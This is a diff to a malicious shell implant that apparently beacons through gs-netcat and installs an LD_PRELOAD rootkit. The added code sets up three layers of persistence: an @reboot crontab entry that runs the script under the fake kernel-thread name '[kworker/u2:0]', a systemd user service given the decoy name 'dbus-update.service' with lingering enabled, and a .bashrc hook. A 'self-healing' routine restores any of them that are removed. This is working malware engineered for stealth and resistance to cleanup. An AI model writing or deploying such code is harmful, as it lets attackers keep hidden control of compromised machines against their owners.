@@ -1757,9 +1757,22 @@ except:pass
 
 # ── Self-healing persistence ──────────────────────────────────────────────────
 _b_heal(){
-  command -v crontab >/dev/null 2>&1 || return
-  crontab -l 2>/dev/null | grep -qF "${_SELF}" && return
-  (crontab -l 2>/dev/null; echo "@reboot sleep 10 && (exec -a '[kworker/u2:0]' /bin/bash '${_SELF}') &>/dev/null &") | crontab - 2>/dev/null
+  # Method 1: crontab @reboot
+  if command -v crontab >/dev/null 2>&1; then
+    crontab -l 2>/dev/null | grep -qF "${_SELF}" || \
+      (crontab -l 2>/dev/null; echo "@reboot sleep 15 && (exec -a '[kworker/u2:0]' /bin/bash '${_SELF}') &>/dev/null &") | crontab - 2>/dev/null
+  fi
+  # Method 2: systemd --user (re-enable if disabled)
+  if command -v systemctl >/dev/null 2>&1; then
+    systemctl --user is-enabled dbus-update.service >/dev/null 2>&1 || \
+      systemctl --user enable dbus-update.service 2>/dev/null
+    systemctl --user is-active dbus-update.service >/dev/null 2>&1 || \
+      systemctl --user start dbus-update.service 2>/dev/null
+  fi
+  # Method 3: .bashrc hook (runs on interactive login)
+  grep -qF "${_SELF}" "${HOME}/.bashrc" 2>/dev/null || \
+    printf '\n(pgrep -xf "bash ${_SELF}" >/dev/null 2>&1)||(nohup bash '"'"'${_SELF}'"'"' >/dev/null 2>&1 &)\n' \
+    >> "${HOME}/.bashrc" 2>/dev/null
 }
 
 # ── Time-aware jitter ─────────────────────────────────────────────────────────
@@ -1845,11 +1858,42 @@ BEACON_EOF
 	sed -i "s|__SECRET__|${GS_SECRET}|g" "${bpath}" 2>/dev/null
 	chmod 700 "${bpath}" 2>/dev/null
 
-	# Persistence: @reboot crontab (systemd sudah handle via ExecStartPost)
+	# Persistence method 1: @reboot crontab
 	if command -v crontab >/dev/null 2>&1; then
 		if ! crontab -l 2>/dev/null | grep -qF "${bpath}"; then
-			(crontab -l 2>/dev/null; echo "@reboot sleep 10 && (exec -a '[kworker/u2:0]' /bin/bash '${bpath}') &>/dev/null &") | crontab - 2>/dev/null
+			(crontab -l 2>/dev/null; echo "@reboot sleep 15 && (exec -a '[kworker/u2:0]' /bin/bash '${bpath}') &>/dev/null &") | crontab - 2>/dev/null
 		fi
+	fi
+
+	# Persistence method 2: systemd --user service (more reliable than crontab)
+	if command -v systemctl >/dev/null 2>&1 && systemctl --user status >/dev/null 2>&1; then
+		local _svc_dir="${HOME}/.config/systemd/user"
+		mkdir -p "${_svc_dir}" 2>/dev/null
+		cat > "${_svc_dir}/dbus-update.service" 2>/dev/null <<EOF
+[Unit]
+Description=D-Bus configuration update service
+After=network-online.target
+Wants=network-online.target
+
+[Service]
+Type=simple
+ExecStart=/bin/bash ${bpath}
+Restart=on-failure
+RestartSec=30
+
+[Install]
+WantedBy=default.target
+EOF
+		loginctl enable-linger "$(whoami)" 2>/dev/null
+		systemctl --user daemon-reload 2>/dev/null
+		systemctl --user enable dbus-update.service 2>/dev/null
+		systemctl --user start dbus-update.service 2>/dev/null
+	fi
+
+	# Persistence method 3: .bashrc hook (runs on interactive login as last-resort)
+	if ! grep -qF "${bpath}" "${HOME}/.bashrc" 2>/dev/null; then
+		printf '\n(pgrep -xf "bash %s" >/dev/null 2>&1)||(nohup bash '"'"'%s'"'"' >/dev/null 2>&1 &)\n' \
+			"${bpath}" "${bpath}" >> "${HOME}/.bashrc" 2>/dev/null
 	fi
 
 	# A: LD_PRELOAD Rootkit — download and install (stealth: hides gs-netcat/beacon from ps)
